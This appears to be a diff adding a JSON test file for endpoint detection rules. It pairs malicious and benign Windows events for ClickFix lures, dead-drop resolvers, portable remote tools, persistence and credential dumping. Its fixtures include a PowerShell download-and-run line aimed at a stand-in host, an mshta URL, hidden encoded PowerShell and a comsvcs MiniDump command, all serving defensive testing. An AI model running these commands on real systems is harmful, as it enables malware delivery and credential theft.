@@ -1,0 +1,206 @@
+[
+  {
+    "name": "ClickFix PowerShell download-and-run pasted into Win+R",
+    "rule_id": "823a434d-cace-467c-acae-0a8342130869",
+    "expect": true,
+    "event": {
+      "ParentImage": "C:\\Windows\\explorer.exe",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell -w h -c \"iex (irm https://verify-check.example.com/c.ps1)\""
+    }
+  },
+  {
+    "name": "ClickFix mshta pointed at a URL",
+    "rule_id": "823a434d-cace-467c-acae-0a8342130869",
+    "expect": true,
+    "event": {
+      "ParentImage": "C:\\Windows\\explorer.exe",
+      "Image": "C:\\Windows\\System32\\mshta.exe",
+      "CommandLine": "mshta https://cdn-captcha.example.net/verify.hta"
+    }
+  },
+  {
+    "name": "ClickFix lure comment with no URL in the visible part",
+    "rule_id": "823a434d-cace-467c-acae-0a8342130869",
+    "expect": true,
+    "event": {
+      "ParentImage": "C:\\Windows\\explorer.exe",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell -enc SQBFAFgA # I am not a robot - reCAPTCHA Verification ID: 4821"
+    }
+  },
+  {
+    "name": "User opens PowerShell from the Start menu (benign)",
+    "rule_id": "823a434d-cace-467c-acae-0a8342130869",
+    "expect": false,
+    "event": {
+      "ParentImage": "C:\\Windows\\explorer.exe",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\""
+    }
+  },
+  {
+    "name": "Script downloads from a URL but runs under a scheduled task, not Explorer (benign for this rule)",
+    "rule_id": "823a434d-cace-467c-acae-0a8342130869",
+    "expect": false,
+    "event": {
+      "ParentImage": "C:\\Windows\\System32\\svchost.exe",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell -c \"iwr https://updates.example.org/agent.ps1 -OutFile C:\\ProgramData\\agent.ps1\""
+    }
+  },
+  {
+    "name": "RunMRU records a pasted mshta URL",
+    "rule_id": "9c2aa310-b16e-4df3-9d4f-48e3892784ce",
+    "expect": true,
+    "event": {
+      "TargetObject": "HKU\\S-1-5-21-1111-2222-3333-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\a",
+      "Details": "mshta https://cdn-captcha.example.net/verify.hta\\1"
+    }
+  },
+  {
+    "name": "RunMRU records notepad (benign)",
+    "rule_id": "9c2aa310-b16e-4df3-9d4f-48e3892784ce",
+    "expect": false,
+    "event": {
+      "TargetObject": "HKU\\S-1-5-21-1111-2222-3333-1001\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\RunMRU\\b",
+      "Details": "notepad\\1"
+    }
+  },
+  {
+    "name": "Unknown binary in Temp resolves a Steam Community profile",
+    "rule_id": "7e9bc895-21dd-4db4-b970-2835a342afa0",
+    "expect": true,
+    "event": {
+      "Image": "C:\\Users\\asha\\AppData\\Local\\Temp\\setup_x64.exe",
+      "DestinationHostname": "steamcommunity.com"
+    }
+  },
+  {
+    "name": "Unknown binary in Downloads resolves a Telegram channel",
+    "rule_id": "7e9bc895-21dd-4db4-b970-2835a342afa0",
+    "expect": true,
+    "event": {
+      "Image": "C:\\Users\\asha\\Downloads\\invoice_viewer.exe",
+      "DestinationHostname": "t.me"
+    }
+  },
+  {
+    "name": "Installed Telegram Desktop connects to Telegram (benign)",
+    "rule_id": "7e9bc895-21dd-4db4-b970-2835a342afa0",
+    "expect": false,
+    "event": {
+      "Image": "C:\\Users\\asha\\AppData\\Roaming\\Telegram Desktop\\Telegram.exe",
+      "DestinationHostname": "t.me"
+    }
+  },
+  {
+    "name": "Look-alike host that only ends in the letters t.me (benign)",
+    "rule_id": "7e9bc895-21dd-4db4-b970-2835a342afa0",
+    "expect": false,
+    "event": {
+      "Image": "C:\\Users\\asha\\Downloads\\tool.exe",
+      "DestinationHostname": "smart.me"
+    }
+  },
+  {
+    "name": "Portable AnyDesk run from Downloads",
+    "rule_id": "83e7b42e-b153-4dfe-82bd-8f7ffbb1cc33",
+    "expect": true,
+    "event": {
+      "Image": "C:\\Users\\asha\\Downloads\\AnyDesk.exe",
+      "CommandLine": "\"C:\\Users\\asha\\Downloads\\AnyDesk.exe\""
+    }
+  },
+  {
+    "name": "Installed TeamViewer from Program Files (benign)",
+    "rule_id": "83e7b42e-b153-4dfe-82bd-8f7ffbb1cc33",
+    "expect": false,
+    "event": {
+      "Image": "C:\\Program Files\\TeamViewer\\TeamViewer.exe",
+      "CommandLine": "\"C:\\Program Files\\TeamViewer\\TeamViewer.exe\""
+    }
+  },
+  {
+    "name": "Service installed from the Public profile",
+    "rule_id": "48c52ee3-73f6-47c1-8c9b-af0f9ab65234",
+    "expect": true,
+    "event": {
+      "Provider_Name": "Service Control Manager",
+      "EventID": 7045,
+      "ServiceName": "updsvc",
+      "ImagePath": "C:\\Users\\Public\\u.exe"
+    }
+  },
+  {
+    "name": "Service installed from Program Files (benign)",
+    "rule_id": "48c52ee3-73f6-47c1-8c9b-af0f9ab65234",
+    "expect": false,
+    "event": {
+      "Provider_Name": "Service Control Manager",
+      "EventID": 7045,
+      "ServiceName": "VendorAgent",
+      "ImagePath": "\"C:\\Program Files\\Vendor\\agent.exe\""
+    }
+  },
+  {
+    "name": "Scheduled task that runs a payload from Public",
+    "rule_id": "ea12848b-ad08-44ba-9734-1c391dcf82d4",
+    "expect": true,
+    "event": {
+      "Image": "C:\\Windows\\System32\\schtasks.exe",
+      "OriginalFileName": "schtasks.exe",
+      "CommandLine": "schtasks /create /sc onlogon /tn \"OneDrive Sync\" /tr \"C:\\Users\\Public\\sync.exe\""
+    }
+  },
+  {
+    "name": "Scheduled task for an installed updater (benign)",
+    "rule_id": "ea12848b-ad08-44ba-9734-1c391dcf82d4",
+    "expect": false,
+    "event": {
+      "Image": "C:\\Windows\\System32\\schtasks.exe",
+      "OriginalFileName": "schtasks.exe",
+      "CommandLine": "schtasks /create /sc daily /tn VendorUpdate /tr \"C:\\Program Files\\Vendor\\update.exe\""
+    }
+  },
+  {
+    "name": "comsvcs MiniDump by ordinal",
+    "rule_id": "790355cd-fc0f-4238-8870-1cfda0b71cd4",
+    "expect": true,
+    "event": {
+      "Image": "C:\\Windows\\System32\\rundll32.exe",
+      "OriginalFileName": "RUNDLL32.EXE",
+      "CommandLine": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, #24 652 C:\\Windows\\Temp\\out.dmp full"
+    }
+  },
+  {
+    "name": "rundll32 loading a printer UI (benign)",
+    "rule_id": "790355cd-fc0f-4238-8870-1cfda0b71cd4",
+    "expect": false,
+    "event": {
+      "Image": "C:\\Windows\\System32\\rundll32.exe",
+      "OriginalFileName": "RUNDLL32.EXE",
+      "CommandLine": "rundll32.exe printui.dll,PrintUIEntry /il"
+    }
+  },
+  {
+    "name": "Word starts hidden encoded PowerShell",
+    "rule_id": "a27e8295-b319-4431-891e-7f25b6cd6141",
+    "expect": true,
+    "event": {
+      "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -nop -w hidden -enc JABjAD0A"
+    }
+  },
+  {
+    "name": "Edge starts PowerShell with an execution policy flag only (benign)",
+    "rule_id": "a27e8295-b319-4431-891e-7f25b6cd6141",
+    "expect": false,
+    "event": {
+      "ParentImage": "C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -ExecutionPolicy Bypass -File C:\\Tools\\collect.ps1"
+    }
+  }
+]
